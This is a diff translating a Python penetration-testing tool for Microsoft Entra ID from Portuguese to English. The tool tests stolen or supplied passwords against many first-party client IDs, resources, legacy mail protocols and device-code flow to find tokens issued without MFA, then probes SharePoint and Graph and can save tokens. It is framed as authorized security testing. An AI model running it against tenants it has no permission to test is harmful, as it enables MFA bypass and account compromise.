+        sys.exit("--resource is required (e.g. graph, arm, aadgraph, devops).")
     res = None
     for item in RESOURCES + EXTENDED_RESOURCES:
         if item["key"] == args.resource.lower():
@@ -983,15 +983,15 @@ def cmd_devicecode(args):
     try:
         dc = json.loads(body)
     except Exception:  # noqa: BLE001
-        print("[!] Falha ao iniciar device code: HTTP {} {}".format(st, body[:300]))
+        print("[!] Failed to start device code: HTTP {} {}".format(st, body[:300]))
         return 2
     if "user_code" not in dc:
-        print("[!] Resposta inesperada: {}".format(body[:300]))
+        print("[!] Unexpected response: {}".format(body[:300]))
         return 2
-    print("\n    Abra : {}".format(dc.get("verification_uri")))
-    print("    Codigo: {}".format(dc.get("user_code")))
-    print("\n    Se o navegador pedir MFA, este recurso esta protegido: cancele (Ctrl+C)")
-    print("    e registre como MFA EXIGIDO. Se concluir sem MFA, o token sera emitido.\n")
+    print("\n    Open  : {}".format(dc.get("verification_uri")))
+    print("    Code  : {}".format(dc.get("user_code")))
+    print("\n    If the browser asks for MFA, this resource is protected: cancel (Ctrl+C)")
+    print("    and record it as MFA REQUIRED. If it completes without MFA, the token is issued.\n")
 
     interval = int(dc.get("interval", 5))
     deadline = time.time() + int(dc.get("expires_in", 900))
@@ -1012,10 +1012,10 @@ def cmd_devicecode(args):
         except Exception:  # noqa: BLE001
             pass
         if payload.get("access_token"):
-            print("[+] TOKEN EMITIDO sem MFA para {}".format(scope))
+            print("[+] TOKEN ISSUED without MFA for {}".format(scope))
             print("    expires_in={}s scope={}".format(payload.get("expires_in"), payload.get("scope", "")[:200]))
             if payload.get("refresh_token"):
-                print("    refresh_token presente: sim (nao exibido)")
+                print("    refresh_token present: yes (not shown)")
             return 0
         err = payload.get("error", "")
         if err == "authorization_pending":
@@ -1024,11 +1024,11 @@ def cmd_devicecode(args):
             interval += 5
             continue
         if err in ("authorization_declined", "expired_token", "bad_verification_code"):
-            print("[!] Fluxo encerrado: {}".format(err))
+            print("[!] Flow ended: {}".format(err))
             return 2
-        print("[!] Erro: {} | {}".format(err, str(payload.get("error_description", ""))[:300]))
+        print("[!] Error: {} | {}".format(err, str(payload.get("error_description", ""))[:300]))
         return 2
-    print("[!] Device code expirou sem conclusao.")
+    print("[!] Device code expired without completion.")
     return 2
 
 
@@ -1060,15 +1060,15 @@ def spo_get(host, token, path, timeout):
 
 def spo_snippet(path, st, body):
     if st == 401:
-        return "token recusado pelo host (audience/host errado ou token invalido)"
+        return "token rejected by the host (wrong audience/host or invalid token)"
     if st == 403:
-        return "token valido, sem permissao neste endpoint"
+        return "valid token, no permission on this endpoint"
     if st != 200:
         return "HTTP {}".format(st)
     try:
         data = json.loads(body)
     except Exception:  # noqa: BLE001
-        return "HTTP 200 (resposta nao-JSON)"
+        return "HTTP 200 (non-JSON response)"
     if path.rstrip("/") == "/_api/web":
         return "Title={} Url={}".format(data.get("Title"), data.get("Url"))
     if path.rstrip("/") == "/_api/site":
@@ -1080,10 +1080,10 @@ def spo_snippet(path, st, body):
 
 def cmd_spo(args):
     if not args.user:
-        sys.exit("--user e obrigatorio no modo spo.")
+        sys.exit("--user is required in spo mode.")
     print("[*] SharePoint | tenant={} user={}".format(args.tenant, args.user))
 
-    # host resolvido antes de pedir a senha: azmap nao precisa de credencial
+    # host resolved before asking for the password: azmap needs no credential
     az = azmap_lookup(args.tenant, args.timeout, enabled=not args.no_azmap, quiet=True)
     if az:
         derived = azmap_hosts(az)
@@ -1092,17 +1092,17 @@ def cmd_spo(args):
         print("    org={} | spo={} | onedrive={}".format(
             derived["org"], derived["sharepoint"], derived["onedrive"]))
     elif not args.no_azmap:
-        print("[!] azmap.dev sem resposta; tentando Graph/DNS.")
+        print("[!] azmap.dev no response; trying Graph/DNS.")
     host, origin = resolve_spo_host(args.tenant, args.sharepoint_host, None, args.timeout, az)
     if host:
-        print("[*] Host do SharePoint: {} ({})".format(host, origin))
+        print("[*] SharePoint host: {} ({})".format(host, origin))
 
     password = get_password(args.user)
     graph_token = None
     if args.skip_preflight:
-        print("[!] Preflight Graph ignorado por --skip-preflight.")
+        print("[!] Graph preflight skipped via --skip-preflight.")
     else:
-        print("\n[*] Preflight Graph (1 tentativa) para validar credencial...")
+        print("\n[*] Graph preflight (1 attempt) to validate the credential...")
         st, _, body = request_token(args.tenant, args.client_id, args.user, password,
                                     "https://graph.microsoft.com/.default", args.timeout)
         status, code, detail = classify(body)
@@ -1111,41 +1111,41 @@ def cmd_spo(args):
         if payload:
             graph_token = payload["access_token"]
         if status == "BAD":
-            print("\n[!] Credencial invalida/indisponivel. Abortando (evita lockout).")
+            print("\n[!] Invalid/unavailable credential. Aborting (avoids lockout).")
             return 2
         jitter_sleep(args.delay)
 
     if not host:
         host, origin = resolve_spo_host(args.tenant, args.sharepoint_host, graph_token, args.timeout, az)
-        print("\n[*] Host do SharePoint: {} ({})".format(host or "NAO ENCONTRADO", origin))
+        print("\n[*] SharePoint host: {} ({})".format(host or "NOT FOUND", origin))
     if not host:
-        print("    Candidatos testados: {}".format(", ".join(candidate_spo_hosts(args.tenant, az))))
-        print("    Alternativas:")
+        print("    Candidates tested: {}".format(", ".join(candidate_spo_hosts(args.tenant, az))))
+        print("    Alternatives:")
         print("      - Graph: GET /v1.0/sites/root?$select=siteCollection -> siteCollection.hostname")
         print("      - SharePoint admin center: https://<prefixo>-admin.sharepoint.com")
-        print("      - informe manualmente: --sharepoint-host <prefixo>.sharepoint.com")
-        print("      - sem SharePoint provisionado, o 500011 e esperado (nao e lacuna)")
+        print("      - provide it manually: --sharepoint-host <prefix>.sharepoint.com")
+        print("      - without SharePoint provisioned, 500011 is expected (not a gap)")
         return 2
 
     scope = "https://{}/.default".format(host)
-    print("\n[*] Token para {}".format(scope))
+    print("\n[*] Token for {}".format(scope))
     st, _, body = request_token(args.tenant, args.client_id, args.user, password, scope, args.timeout)
     status, code, detail = classify(body)
     print("    HTTP {} | {} | {}".format(st, code, detail))
     payload = parse_token(body)
     if not payload:
         if code == "AADSTS500011":
-            print("\n[!] Resource principal inexistente para esse host.")
-            print("    O SharePoint so aceita https://<prefixo>.sharepoint.com (site raiz)")
-            print("    e https://<prefixo>-my.sharepoint.com (OneDrive). Dominio de e-mail nao serve.")
-            print("    Confirme o hostname real via Graph /sites/root ou SharePoint admin center.")
+            print("\n[!] Resource principal does not exist for this host.")
+            print("    SharePoint only accepts https://<prefix>.sharepoint.com (root site)")
+            print("    and https://<prefix>-my.sharepoint.com (OneDrive). The email domain does not work.")
+            print("    Confirm the real hostname via Graph /sites/root or the SharePoint admin center.")
         return 2
 
     token = payload["access_token"]
     results = [{"key": "sharepoint_token", "host": host, "scope": scope, "status": "TOKEN",
                 "code": code, "detail": detail}]
-    print("\n[*] Probes read-only em https://{}".format(host))
-    print("    {:<10} {:<5} {}".format("ENDPOINT", "HTTP", "RESULTADO"))
+    print("\n[*] Read-only probes on https://{}".format(host))
+    print("    {:<10} {:<5} {}".format("ENDPOINT", "HTTP", "RESULT"))
     print("    " + "-" * 90)
     for name, path in SPO_CHECKS:
         url, st, hdrs, body = spo_get(host, token, path, args.timeout)
@@ -1171,12 +1171,12 @@ def cmd_spo(args):
                 results.append({"key": "onedrive_" + name, "url": url, "status": st, "detail": snippet})
                 jitter_sleep(min(args.delay, 1.5))
 
-    print("\n[*] Leitura do resultado")
-    print("    token emitido + web 200  => acesso real ao site raiz sem MFA (achado)")
-    print("    token 50076              => MFA/CA barrou o SharePoint")
-    print("    token 500011             => host errado ou SPO nao provisionado")
-    print("    web 401 com token        => audience/host incorreto")
-    print("    web 403 com token        => token valido, sem permissao no site")
+    print("\n[*] Reading the result")
+    print("    token issued + web 200   => real access to the root site without MFA (finding)")
+    print("    token 50076              => MFA/CA blocked SharePoint")
+    print("    token 500011             => wrong host or SPO not provisioned")
+    print("    web 401 with token       => wrong audience/host")
+    print("    web 403 with token       => valid token, no permission on the site")
 
     if args.report:
         write_report(args.report, {"tenant": args.tenant, "user": args.user, "mode": "spo",
@@ -1188,12 +1188,12 @@ def cmd_spo(args):
 # ---------------------------------------------------------------------------
 # check-all
 # ---------------------------------------------------------------------------
-# Clientes publicos first-party (FOCI). Fonte: known-foci-clients.csv do
-# Secureworks e "Verify first-party Microsoft applications in sign-in reports"
-# (learn.microsoft.com). Cada um e um service principal distinto: muda o
-# "client app" avaliado pela CA e o conjunto de permissoes pre-consentidas.
+# First-party public clients (FOCI). Source: Secureworks known-foci-clients.csv
+# and "Verify first-party Microsoft applications in sign-in reports"
+# (learn.microsoft.com). Each is a distinct service principal: it changes the
+# "client app" evaluated by CA and the set of pre-consented permissions.
 CLIENTS = [
-    {"id": "d3590ed6-52b3-4102-aeff-aad2292ab01c", "label": "Microsoft Office", "note": "desktop, escopos amplos"},
+    {"id": "d3590ed6-52b3-4102-aeff-aad2292ab01c", "label": "Microsoft Office", "note": "desktop, broad scopes"},
     {"id": "04b07795-8ddb-461a-bbee-02f9e1bf7b46", "label": "Azure CLI", "note": "FOCI"},
     {"id": "1950a258-227b-4e31-a9cf-717495945fc2", "label": "Azure PowerShell", "note": "FOCI"},
     {"id": "1fec8e78-bcec-4aaf-ab1b-5451cc387264", "label": "Microsoft Teams", "note": "FOCI"},
@@ -1203,10 +1203,10 @@ CLIENTS = [
     {"id": "af124e86-4e96-495a-b70a-90f90ab96707", "label": "OneDrive iOS", "note": "FOCI"},
     {"id": "00b41c95-dab0-4487-9791-b9d2c32c80f2", "label": "Office 365 Management", "note": "FOCI"},
     {"id": "26a7ee05-5602-4d76-a7ba-eae8b7b67941", "label": "Windows Search", "note": "FOCI"},
-    {"id": "4813382a-8fa7-425e-ab75-3b753aab3abb", "label": "Microsoft Authenticator", "note": "FOCI, ROPC tende a falhar"},
+    {"id": "4813382a-8fa7-425e-ab75-3b753aab3abb", "label": "Microsoft Authenticator", "note": "FOCI, ROPC tends to fail"},
 ]
 
-# Audiences no formato v1 (resource=), que e um caminho de emissao distinto do scope= v2.
+# v1-format audiences (resource=), a distinct issuance path from v2 scope=.
 RESOURCE_V1 = {
     "graph": "https://graph.microsoft.com",
     "aadgraph": "https://graph.windows.net",
@@ -1222,11 +1222,11 @@ RESOURCE_V1 = {
 CANARY_KEYS = ["graph", "exchange", "arm", "aadgraph", "sharepoint", "devops"]
 RANK = {"TOKEN": 4, "MFA": 3, "BLOCKED": 2, "OTHER": 1, "BAD": 0}
 STATUS_TAG = {"TOKEN": "[+] TOKEN", "MFA": "[-] MFA", "BLOCKED": "[-] CA",
-              "OTHER": "[?] outros", "BAD": "[!] falha"}
+              "OTHER": "[?] others", "BAD": "[!] fail"}
 
 
 def short_target(scope):
-    """Encurta o alvo para caber na coluna: tira https:// e /.default."""
+    """Shorten the target to fit the column: strip https:// and /.default."""
     s = scope or ""
     if s.endswith("/.default"):
         s = s[: -len("/.default")]
@@ -1240,7 +1240,7 @@ def short_clients(names, limit=3):
     names = sorted(set(names))
     if len(names) <= limit:
         return ", ".join(names)
-    return "{} e +{} (todos os {} clientes)".format(", ".join(names[:limit]), len(names) - limit, len(names))
+    return "{} and +{} (all {} clients)".format(", ".join(names[:limit]), len(names) - limit, len(names))
 
 
 def upn_plausible(user):
@@ -1254,9 +1254,9 @@ def upn_plausible(user):
 
 def cmd_check_all(args):
     if args.skip_preflight:
-        sys.exit("--check-all exige o preflight: ele e o gate que impede lockout ao multiplicar tentativas.")
+        sys.exit("--check-all requires the preflight: it is the gate that prevents lockout when multiplying attempts.")
     if not args.user:
-        sys.exit("--user <upn> e obrigatorio no check-all.")
+        sys.exit("--user <upn> is required in check-all.")
     tenant = args.tenant
     user = args.user
     sp_host = sp_host_for(tenant, args.sharepoint_host)
@@ -1272,40 +1272,40 @@ def cmd_check_all(args):
     canaries = [k for k in CANARY_KEYS if k in by_key]
     v1_keys = [k for k in RESOURCE_V1 if k in by_key]
 
-    # graph e coberto pelo preflight, entao a fase 2 gasta len(resources) - 1.
-    # O legado nao entra no contador de tokens (sao requisicoes de protocolo).
+    # graph is covered by the preflight, so phase 2 spends len(resources) - 1.
+    # Legacy does not count toward the token budget (they are protocol requests).
     est_tokens = 1 + (len(resources) - 1) + len(clients) * len(canaries) + len(v1_keys)
     est_legacy = 0 if args.skip_legacy else 6
     print("[*] CHECK-ALL | tenant={} user={}".format(tenant, user))
-    print("[*] Clientes: {} | Recursos: {} | Canarios: {} | v1: {}".format(
+    print("[*] Clients: {} | Resources: {} | Canaries: {} | v1: {}".format(
         len(clients), len(resources), len(canaries), len(v1_keys)))
 
     if args.dry_run:
-        print("\n[*] Plano (nenhuma requisicao sera enviada)")
-        print("    0. recon publico            : azmap + getuserrealm + OpenID (3 req)")
-        print("    1. preflight (gate)         : 1 ROPC Graph com {}".format(primary))
-        print("    2. matriz v2 (scope)        : {} recursos x cliente primario".format(len(resources)))
+        print("\n[*] Plan (no request will be sent)")
+        print("    0. public recon             : azmap + getuserrealm + OpenID (3 req)")
+        print("    1. preflight (gate)         : 1 ROPC Graph with {}".format(primary))
+        print("    2. v2 matrix (scope)        : {} resources x primary client".format(len(resources)))
         for res in resources:
             print("         - {:<14} {}".format(res["key"], res["scope"].format(sp_host=sp_host)))
-        print("    3. varredura client-id      : {} clientes x {} canarios".format(len(clients), len(canaries)))
+        print("    3. client-id sweep          : {} clients x {} canaries".format(len(clients), len(canaries)))
         for cli in clients:
             print("         - {:<26} {} ({})".format(cli["label"][:26], cli["id"], cli["note"]))
         print("    4. endpoint v1 (resource=)  : {}".format(", ".join(v1_keys)))
-        print("    5. protocolos legados       : EWS, Autodiscover, EAS, SMTP, IMAP, POP")
-        print("    6. device code              : {}".format("1 fluxo interativo" if args.devicecode else "desativado (use --devicecode)"))
-        print("\n    budget estimado: ~{} requisicoes de token + {} de legado = {} | teto: {} | delay: {:.1f}s".format(
+        print("    5. legacy protocols         : EWS, Autodiscover, EAS, SMTP, IMAP, POP")
+        print("    6. device code              : {}".format("1 interactive flow" if args.devicecode else "disabled (use --devicecode)"))
+        print("\n    estimated budget: ~{} token requests + {} legacy = {} | cap: {} | delay: {:.1f}s".format(
             est_tokens, est_legacy, est_tokens + est_legacy, args.max_requests, args.delay))
-        print("    [i] o host do SharePoint em runtime vem do azmap tenant_name")
-        print("\n[dry-run] Nenhuma requisicao enviada.")
+        print("    [i] the SharePoint host at runtime comes from the azmap tenant_name")
+        print("\n[dry-run] No request sent.")
         return 0
 
     if not upn_plausible(user):
-        print("\n[!] UPN invalido: {}".format(user))
-        print("    Informe um UPN real do tenant. Um UPN inexistente retorna 50034 e aborta no preflight.")
+        print("\n[!] Invalid UPN: {}".format(user))
+        print("    Provide a real tenant UPN. A nonexistent UPN returns 50034 and aborts at the preflight.")
         return 2
 
     # ---------- 0. recon ----------
-    print("\n[0] Recon publico")
+    print("\n[0] Public recon")
     st, _, body = http_request(
         REALM_URL + "?" + urllib.parse.urlencode({"login": "probe@" + tenant, "json": "1"}),
         timeout=args.timeout)
@@ -1319,7 +1319,7 @@ def cmd_check_all(args):
         print("    CloudInstance : {}".format(realm.get("CloudInstanceName")))
         print("    Federation    : {}".format(realm.get("FederationBrandName") or "-"))
     else:
-        print("    [!] getuserrealm HTTP {} (tenant invalido?)".format(st))
+        print("    [!] getuserrealm HTTP {} (invalid tenant?)".format(st))
 
     az = azmap_lookup(tenant, args.timeout, enabled=not args.no_azmap, quiet=True)
     if az:
@@ -1332,7 +1332,7 @@ def cmd_check_all(args):
             if "{sp_host}" in res["scope"]:
                 res["scope"] = res["scope"].format(sp_host=sp_host)
     else:
-        print("    [!] azmap indisponivel; SharePoint por heuristica ({})".format(sp_host))
+        print("    [!] azmap unavailable; SharePoint by heuristic ({})".format(sp_host))
         for res in resources:
             if "{sp_host}" in res["scope"]:
                 res["scope"] = res["scope"].format(sp_host=sp_host)
@@ -1343,22 +1343,22 @@ def cmd_check_all(args):
            "results": [], "tokens": {}, "abort": None, "bad": 0, "sp_host": sp_host}
 
     # ---------- 1. preflight ----------
-    print("\n[1] Preflight (gate) - 1 tentativa")
+    print("\n[1] Preflight (gate) - 1 attempt")
     payload = attempt_token(ctx, primary, "Microsoft Office", "https://graph.microsoft.com/.default", "graph", "v2", force=True)
     last = ctx["results"][-1] if ctx["results"] else {}
     code = last.get("code")
     status = last.get("status")
 
-    # O gate e a CREDENCIAL, nao o token. 50076/50079/50158/53003 significam que a
-    # senha esta correta e so o MFA/CA barrou aquele recurso: e exatamente o cenario
-    # que este teste investiga, entao a varredura continua.
+    # The gate is the CREDENTIAL, not the token. 50076/50079/50158/53003 mean the
+    # password is correct and only MFA/CA blocked that resource: exactly the
+    # scenario this test investigates, so the sweep continues.
     if ctx["abort"] or status == "BAD":
-        print("\n[!] Preflight reprovou a credencial ({}). Abortando antes de multiplicar tentativas.".format(code))
+        print("\n[!] Preflight rejected the credential ({}). Aborting before multiplying attempts.".format(code))
         if code in ("AADSTS50126", "AADSTS50034"):
-            print("    Senha ou UPN invalidos. Confirme a credencial antes de repetir.")
+            print("    Invalid password or UPN. Confirm the credential before retrying.")
         elif code == "AADSTS50053":
-            print("    Conta em smart lockout. Aguarde o lockout expirar.")
-        print("    Total de requisicoes de senha enviadas: {}".format(ctx["requests"]))
+            print("    Account in smart lockout. Wait for the lockout to expire.")
+        print("    Total password requests sent: {}".format(ctx["requests"]))
         if args.report:
             write_report(args.report, {"tenant": tenant, "user": user, "mode": "check-all",
                                        "azmap": az, "aborted": "preflight", "results": ctx["results"],
@@ -1366,24 +1366,24 @@ def cmd_check_all(args):
         return 2
 
     if payload:
-        print("    -> credencial valida E token emitido sem MFA")
+        print("    -> valid credential AND token issued without MFA")
     else:
-        print("    -> credencial VALIDA; MFA/CA barrou apenas o Graph ({}).".format(code))
-        print("       Seguindo para os outros recursos e protocolos: e aqui que mora a lacuna.")
+        print("    -> VALID credential; MFA/CA blocked only Graph ({}).".format(code))
+        print("       Continuing to the other resources and protocols: this is where the gap lives.")
 
-    # ---------- 2. matriz v2 ----------
-    print("\n[2] Matriz v2 (scope) - cliente {}".format(primary))
+    # ---------- 2. v2 matrix ----------
+    print("\n[2] v2 matrix (scope) - client {}".format(primary))
     for res in resources:
         if res["key"] == "graph":
-            continue  # coberto pelo preflight
+            continue  # covered by the preflight
         attempt_token(ctx, primary, "Microsoft Office", res["scope"], res["key"], "v2")
         if ctx["abort"]:
             break
 
-    # ---------- 3. varredura de client-id ----------
+    # ---------- 3. client-id sweep ----------
     if not ctx["abort"]:
-        print("\n[3] Varredura client-id x canarios")
-        print("    {:<26} {:<30} {}".format("CLIENTE", "CANARIO", "RESULTADO"))
+        print("\n[3] client-id sweep x canaries")
+        print("    {:<26} {:<30} {}".format("CLIENT", "CANARY", "RESULT"))
         print("    " + "-" * 88)
         for cli in clients:
             if ctx["abort"]:
@@ -1402,7 +1402,7 @@ def cmd_check_all(args):
 
     # ---------- 4. endpoint v1 ----------
     if not ctx["abort"]:
-        print("\n[4] Endpoint v1 (resource=) - caminho de emissao distinto")
+        print("\n[4] v1 endpoint (resource=) - distinct issuance path")
         for key in v1_keys:
             if ctx["abort"]:
                 break
@@ -1410,23 +1410,23 @@ def cmd_check_all(args):
             resource = raw.format(sp_host=sp_host) if "{sp_host}" in raw else raw
             attempt_token(ctx, primary, "Microsoft Office", resource, key, "v1")
 
-    # ---------- 5. legados ----------
+    # ---------- 5. legacy ----------
     legacy_results = []
     if not ctx["abort"] and not args.skip_legacy:
-        print("\n[5] Protocolos legados")
+        print("\n[5] Legacy protocols")
         legacy_results = run_legacy_checks(user, password, args.timeout, args.delay)
 
     # ---------- 6. device code ----------
     dc_result = None
     if not ctx["abort"] and args.devicecode:
-        print("\n[6] Device code (interativo)")
-        print("    Requer concluir o login no navegador. Se pedir MFA, o recurso esta protegido.")
+        print("\n[6] Device code (interactive)")
+        print("    Requires completing the browser login. If it asks for MFA, the resource is protected.")
         dc_result = devicecode_probe(tenant, primary, "https://graph.microsoft.com/.default", args.timeout)
 
     # ---------- probes ----------
     probe_results = []
     if args.probe and ctx["tokens"]:
-        print("\n[*] Probes read-only com os tokens obtidos")
+        print("\n[*] Read-only probes with the obtained tokens")
         seen = set()
         for (cid, key), token in ctx["tokens"].items():
             if key in seen:
@@ -1442,7 +1442,7 @@ def cmd_check_all(args):
                 probe_results.append({"resource": key, **probe})
                 jitter_sleep(min(args.delay, 1.5))
 
-    # ---------- resumo ----------
+    # ---------- summary ----------
     print_summary(ctx, legacy_results)
 
     if args.save_tokens and ctx["tokens"]:
@@ -1453,7 +1453,7 @@ def cmd_check_all(args):
         with open(path, "w", encoding="utf-8") as fh:
             json.dump(out, fh)
         os.chmod(path, 0o600)
-        print("\n[*] Tokens salvos em {} (0600). Apague ao final do teste.".format(path))
+        print("\n[*] Tokens saved to {} (0600). Delete them when the test is done.".format(path))
 
     if args.report:
         write_report(args.report, {"tenant": tenant, "user": user, "mode": "check-all",
@@ -1466,7 +1466,7 @@ def cmd_check_all(args):
 
 
 def attempt_token(ctx, client_id, client_label, scope, resource_key, endpoint="v2", force=False, quiet=False):
-    """Uma tentativa de token com budget, abort e registro. Retorna payload ou None."""
+    """One token attempt with budget, abort and logging. Returns payload or None."""
     if ctx["abort"] or (not force and ctx["requests"] >= ctx["max_requests"]):
         return None
     if endpoint == "v1":
@@ -1484,7 +1484,7 @@ def attempt_token(ctx, client_id, client_label, scope, resource_key, endpoint="v
     payload = parse_token(body)
     if payload:
         status = "TOKEN"
-        detail = "token emitido sem MFA"
+        detail = "token issued without MFA"
         ctx["tokens"][(client_id, resource_key)] = payload["access_token"]
     rec = {"client_id": client_id, "client": client_label, "resource": resource_key,
            "endpoint": endpoint, "target": scope, "http": st, "status": status,
@@ -1496,12 +1496,12 @@ def attempt_token(ctx, client_id, client_label, scope, resource_key, endpoint="v
             resource_key, (prefix + short_target(scope))[:46], STATUS_TAG.get(status, "?"), code))
     if code == "AADSTS50053":
         ctx["abort"] = "smart lockout (AADSTS50053)"
-        print("\n[!] Smart lockout detectado. Abortando imediatamente.")
+        print("\n[!] Smart lockout detected. Aborting immediately.")
     elif status == "BAD":
         ctx["bad"] += 1
         if ctx["bad"] >= 2:
-            ctx["abort"] = "2 falhas de credencial consecutivas"
-            print("\n[!] Duas falhas de credencial seguidas. Abortando para evitar bloqueio.")
+            ctx["abort"] = "2 consecutive credential failures"
+            print("\n[!] Two credential failures in a row. Aborting to avoid a lockout.")
     else:
         ctx["bad"] = 0
     jitter_sleep(ctx["delay"])
@@ -1509,7 +1509,7 @@ def attempt_token(ctx, client_id, client_label, scope, resource_key, endpoint="v
 
 
 def run_legacy_checks(user, password, timeout, delay):
-    """Roda os protocolos legados e devolve os resultados."""
+    """Run the legacy protocols and return the results."""
     checks = [
         ("EWS (Basic)", legacy_ews),
         ("Autodiscover (Basic)", legacy_autodiscover),
@@ -1518,7 +1518,7 @@ def run_legacy_checks(user, password, timeout, delay):
         ("IMAP (993)", legacy_imap),
         ("POP (995)", legacy_pop),
     ]
-    print("    {:<28} {:<10} {}".format("PROTOCOLO", "RESULTADO", "DETALHE"))
+    print("    {:<28} {:<10} {}".format("PROTOCOL", "RESULT", "DETAIL"))
     print("    " + "-" * 100)
     results = []
     for name, fn in checks:
@@ -1539,29 +1539,29 @@ def run_legacy_checks(user, password, timeout, delay):
 
 
 def devicecode_probe(tenant, client_id, scope, timeout):
-    """Device code nao interativo: inicia o fluxo e devolve o codigo para o usuario."""
+    """Non-interactive device code: start the flow and return the code to the user."""
     st, _, body = post_form(DEVICECODE_URL.format(tenant=tenant),
                             {"client_id": client_id, "scope": scope + " openid profile offline_access"},
                             timeout=timeout)
     try:
         dc = json.loads(body)
     except Exception:  # noqa: BLE001
-        return {"error": "resposta invalida", "http": st}
+        return {"error": "invalid response", "http": st}
     if "user_code" not in dc:
-        return {"error": dc.get("error_description") or "sem user_code", "http": st}
+        return {"error": dc.get("error_description") or "no user_code", "http": st}
     print("    Abra : {}".format(dc.get("verification_uri")))
-    print("    Codigo: {}".format(dc.get("user_code")))
-    print("    (conclua no navegador; se pedir MFA, o recurso esta protegido)")
+    print("    Code  : {}".format(dc.get("user_code")))
+    print("    (complete it in the browser; if it asks for MFA, the resource is protected)")
     return {"verification_uri": dc.get("verification_uri"), "user_code": dc.get("user_code"),
             "expires_in": dc.get("expires_in")}
 
 
 def print_summary(ctx, legacy_results):
     results = ctx["results"]
-    print("\n[*] RESUMO")
-    print("    requisicoes de token: {} (teto {})".format(ctx["requests"], ctx["max_requests"]))
+    print("\n[*] SUMMARY")
+    print("    token requests: {} (cap {})".format(ctx["requests"], ctx["max_requests"]))
     if ctx["abort"]:
-        print("    ABORTADO: {}".format(ctx["abort"]))
+        print("    ABORTED: {}".format(ctx["abort"]))
 
     gaps = [r for r in results if r["status"] == "TOKEN"]
     mfa = sorted({r["resource"] for r in results if r["status"] == "MFA"})
@@ -1569,26 +1569,26 @@ def print_summary(ctx, legacy_results):
     other = sorted({r["resource"] for r in results if r["status"] == "OTHER"})
 
     if gaps:
-        print("\n    [+] LACUNAS (token emitido sem MFA)")
+        print("\n    [+] GAPS (token issued without MFA)")
         seen = {}
         for r in gaps:
             seen.setdefault(r["resource"], []).append(r["client"])
         for key, who in seen.items():
             print("        {:<14} {}".format(key, short_clients(who)))
     else:
-        print("\n    [+] Nenhum token emitido: a CA cobriu todos os recursos testados.")
+        print("\n    [+] No token issued: CA covered all tested resources.")
 
-    print("    [-] MFA exigido     : {}".format(", ".join(mfa) or "-"))
-    print("    [-] Bloqueado por CA: {}".format(", ".join(blocked) or "-"))
-    print("    [?] Outros          : {}".format(", ".join(other) or "-"))
+    print("    [-] MFA required    : {}".format(", ".join(mfa) or "-"))
+    print("    [-] Blocked by CA   : {}".format(", ".join(blocked) or "-"))
+    print("    [?] Others          : {}".format(", ".join(other) or "-"))
 
     if legacy_results:
         ok = [r["protocol"] for r in legacy_results if r["status"] == "OK"]
-        print("    [legado] aceitou senha: {}".format(", ".join(ok) or "nenhum"))
+        print("    [legacy] accepted password: {}".format(", ".join(ok) or "none"))
 
     if gaps:
-        print("\n    [!] Token nao prova acesso a dados: rode com --probe para ler /me, /users,")
-        print("        /subscriptions, EWS etc. e so entao trate como achado.")
+        print("\n    [!] A token does not prove data access: run with --probe to read /me, /users,")
+        print("        /subscriptions, EWS etc., and only then treat it as a finding.")
 
 
 # Preflight AADSTS codes that PROVE the credential is wrong (not merely blocked
@@ -1689,9 +1689,9 @@ def compute_verdict(data):
 def print_verdict(v):
     """Print the verdict as a clearly-parseable block for the execution log."""
     print("\n[VERDICT]")
-    print("    false_positive   : {}".format("SIM" if v["false_positive"] else "nao"))
-    print("    credential_valid : {}".format("SIM" if v["credential_valid"] else "nao"))
-    print("    mfa_bypass       : {}".format("SIM" if v["mfa_bypass"] else "nao"))
+    print("    false_positive   : {}".format("YES" if v["false_positive"] else "no"))
+    print("    credential_valid : {}".format("YES" if v["credential_valid"] else "no"))
+    print("    mfa_bypass       : {}".format("YES" if v["mfa_bypass"] else "no"))
     if v["token_gaps"]:
         labels = []
         for g in v["token_gaps"]:
@@ -1699,14 +1699,14 @@ def print_verdict(v):
             if g.get("client"):
                 lab += " ({})".format(g["client"])
             labels.append(lab)
-        print("    token sem MFA    : {}".format(", ".join(labels)))
+        print("    token w/o MFA    : {}".format(", ".join(labels)))
     if v["legacy_accepted"]:
-        print("    legado aceitou   : {}".format(
+        print("    legacy accepted  : {}".format(
             ", ".join(l.get("protocol", "?") for l in v["legacy_accepted"])))
     if v["mfa_bypass"]:
-        print("\n[!!] BYPASS DE MFA CONFIRMADO: a senha foi aceita sem completar o MFA.")
+        print("\n[!!] MFA BYPASS CONFIRMED: the password was accepted without completing MFA.")
     elif v["false_positive"]:
-        print("\n[!] FALSO POSITIVO: a credencial e invalida (senha errada ou usuario inexistente).")
+        print("\n[!] FALSE POSITIVE: the credential is invalid (wrong password or nonexistent user).")
 
 
 def write_report(path, data):
@@ -1715,7 +1715,7 @@ def write_report(path, data):
     data["verdict"] = compute_verdict(data)
     with open(os.path.expanduser(path), "w", encoding="utf-8") as fh:
         json.dump(data, fh, indent=2, ensure_ascii=False)
-    print("\n[*] Relatorio JSON salvo em {}".format(path))
+    print("\n[*] JSON report saved to {}".format(path))
     print_verdict(data["verdict"])
 
 
@@ -1724,65 +1724,65 @@ KNOWN_CMDS = {"recon", "matrix", "legacy", "devicecode", "spo", "check-all"}
 
 def main():
     argv = sys.argv[1:]
-    # permite a forma curta:  script --check-all --tenant X --user Y
+    # allow the short form:  script --check-all --tenant X --user Y
     if "--check-all" in argv:
         argv = [a for a in argv if a != "--check-all"]
         if KNOWN_CMDS & set(argv):
-            sys.exit("Use --check-all sozinho, sem subcomando.")
+            sys.exit("Use --check-all on its own, without a subcommand.")
         argv = ["check-all"] + argv
 
-    parser = argparse.ArgumentParser(description="Matriz de lacunas de MFA/CA no Entra ID (uso autorizado).")
+    parser = argparse.ArgumentParser(description="MFA/CA gap matrix on Entra ID (authorized use).")
     sub = parser.add_subparsers(dest="cmd", required=True)
 
     common = argparse.ArgumentParser(add_help=False)
-    common.add_argument("--tenant", help="dominio ou tenant id (padrao: dominio do --user)")
-    common.add_argument("--user", help="UPN do usuario")
+    common.add_argument("--tenant", help="domain or tenant id (default: domain of --user)")
+    common.add_argument("--user", help="user UPN")
     common.add_argument("--timeout", type=int, default=20)
-    common.add_argument("--delay", type=float, default=3.0, help="segundos entre requisicoes (padrao 3)")
+    common.add_argument("--delay", type=float, default=3.0, help="seconds between requests (default 3)")
     common.add_argument("--client-id", default=DEFAULT_CLIENT)
-    common.add_argument("--sharepoint-host", help="ex.: contoso.sharepoint.com")
-    common.add_argument("--report", help="salva relatorio JSON (sem senha/token)")
+    common.add_argument("--sharepoint-host", help="e.g. contoso.sharepoint.com")
